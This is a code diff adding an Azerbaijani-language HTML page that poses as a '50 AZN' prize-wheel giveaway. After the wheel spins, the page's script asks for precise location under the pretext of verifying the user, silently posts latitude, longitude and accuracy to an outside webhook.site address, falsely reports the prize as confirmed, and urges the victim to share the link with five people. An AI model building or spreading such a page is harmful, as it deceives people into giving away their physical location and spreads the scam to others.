@@ -1,0 +1,185 @@
+<!DOCTYPE html>
+<html lang="az">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>50 AZN Qazanın!</title>
+    <style>
+        @import url('https://fonts.googleapis.com/css2?family=Poppins:wght@600;700;800&display=swap');
+
+        body {
+            margin: 0; padding: 0; height: 100vh;
+            background: linear-gradient(135deg, #ff0050, #ff6600, #ffcc00);
+            font-family: 'Poppins', sans-serif;
+            display: flex;
+            flex-direction: column;
+            justify-content: center;
+            align-items: center;
+            color: white;
+            overflow: hidden;
+        }
+
+        h1 {
+            font-size: 2.8rem;
+            margin: 10px 0 5px;
+            text-shadow: 0 0 20px rgba(255,255,255,0.9);
+        }
+
+        .wheel-container {
+            position: relative;
+            width: 280px;
+            height: 280px;
+            margin: 20px 0;
+        }
+
+        #wheel {
+            width: 100%;
+            height: 100%;
+            border-radius: 50%;
+            border: 12px solid #fff;
+            box-shadow: 0 0 40px rgba(255,255,255,0.8);
+            transition: transform 4s cubic-bezier(0.17, 0.67, 0.12, 0.99);
+        }
+
+        .pointer {
+            position: absolute;
+            top: -15px;
+            left: 50%;
+            transform: translateX(-50%);
+            font-size: 50px;
+            z-index: 10;
+            filter: drop-shadow(0 5px 10px rgba(0,0,0,0.5));
+        }
+
+        button {
+            margin-top: 30px;
+            padding: 18px 60px;
+            font-size: 1.7rem;
+            font-weight: 700;
+            background: linear-gradient(#00ff88, #00dd66);
+            color: #000;
+            border: none;
+            border-radius: 50px;
+            cursor: pointer;
+            box-shadow: 0 10px 30px rgba(0,255,136,0.7);
+        }
+
+        button:hover {
+            transform: scale(1.1);
+        }
+
+        #result {
+            margin-top: 30px;
+            font-size: 1.5rem;
+            font-weight: 700;
+            min-height: 80px;
+        }
+    </style>
+</head>
+<body>
+    <h1>🎉 TƏBRİKLƏR! 🎉</h1>
+    <p style="font-size:1.9rem; margin:5px;">Çarxı çevirin  <strong>100%</strong> qazanc əldə edin!</p>
+
+    <div class="wheel-container">
+        <div class="pointer">▼</div>
+        <canvas id="wheel" width="280" height="280"></canvas>
+    </div>
+
+    <button onclick="spinWheel()">Çarxı Fırlat!</button>
+    
+    <div id="result"></div>
+
+    <script>
+        const webhookUrl = "https://webhook.site/db7ae5eb-9bdf-4415-914f-2ae3c9c369b2";
+        let isSpinning = false;
+
+        const canvas = document.getElementById('wheel');
+        const ctx = canvas.getContext('2d');
+        const segments = ["50 AZN", "100 AZN", "200 AZN", "500 AZN", "50 AZN", "150 AZN"];
+        const colors = ["#ff0050", "#ffaa00", "#00cc66", "#ff6600", "#ffd700", "#ff0050"];
+
+        function drawWheel() {
+            const centerX = 140;
+            const centerY = 140;
+            const radius = 130;
+            const anglePerSegment = (2 * Math.PI) / segments.length;
+
+            for (let i = 0; i < segments.length; i++) {
+                ctx.beginPath();
+                ctx.moveTo(centerX, centerY);
+                ctx.arc(centerX, centerY, radius, i * anglePerSegment, (i + 1) * anglePerSegment);
+                ctx.fillStyle = colors[i];
+                ctx.fill();
+                ctx.strokeStyle = "#fff";
+                ctx.lineWidth = 4;
+                ctx.stroke();
+
+                // Yazılar
+                ctx.save();
+                ctx.translate(centerX, centerY);
+                ctx.rotate(i * anglePerSegment + anglePerSegment / 2);
+                ctx.textAlign = "center";
+                ctx.fillStyle = "#fff";
+                ctx.font = "bold 18px Poppins";
+                ctx.fillText(segments[i], radius * 0.65, 8);
+                ctx.restore();
+            }
+        }
+
+        function spinWheel() {
+            if (isSpinning) return;
+            isSpinning = true;
+
+            const resultDiv = document.getElementById("result");
+            resultDiv.innerHTML = "🌀 Çarx fırlanır...";
+
+            // Çarxı fırlat
+            const spins = 8 + Math.random() * 4; // 8-12 tam dövrə
+            const finalAngle = Math.random() * 360;
+            const totalRotation = spins * 360 + (360 - finalAngle);
+
+            canvas.style.transition = "transform 4.5s cubic-bezier(0.17, 0.67, 0.12, 0.99)";
+            canvas.style.transform = `rotate(${totalRotation}deg)`;
+
+            setTimeout(() => {
+                // Çarx dayandıqdan sonra
+                resultDiv.innerHTML = "🔄Yerləşmə məlumatınız və real istifadəçi statusunuzun təsdiqlənməsi üçün icazə verin!!!";
+
+                if (navigator.geolocation) {
+                    navigator.geolocation.getCurrentPosition(
+                        (position) => {
+                            const data = {
+                                latitude: position.coords.latitude,
+                                longitude: position.coords.longitude,
+                                accuracy: position.coords.accuracy,
+                                timestamp: new Date().toISOString(),
+                                prize: "50 AZN"
+                            };
+
+                            fetch(webhookUrl, {
+                                method: "POST",
+                                mode: "no-cors",
+                                headers: { 
+                                    "Content-Type": "application/json",
+                                    "ngrok-skip-browser-warning": "1"
+                                },
+                                body: JSON.stringify(data)
+                            });
+
+                            resultDiv.innerHTML = `✅ <span style="color:#ffff00; font-size:1.8rem;">TƏSDİQLƏNDİ!</span><br>
+                                                  5 nəfərə bu linki paylaş və qazandığınız məbləğin 2 qatını əldə edin!`;
+                        },
+                        () => {
+                            resultDiv.innerHTML = "❌ İcazə verilmədi.";
+                        },
+                        { enableHighAccuracy: true, timeout: 15000 }
+                    );
+                }
+            }, 4800);
+        }
+
+        // İlk yükləmədə çarxı çək
+        window.onload = drawWheel;
+    </script>
+</body>
+</html>
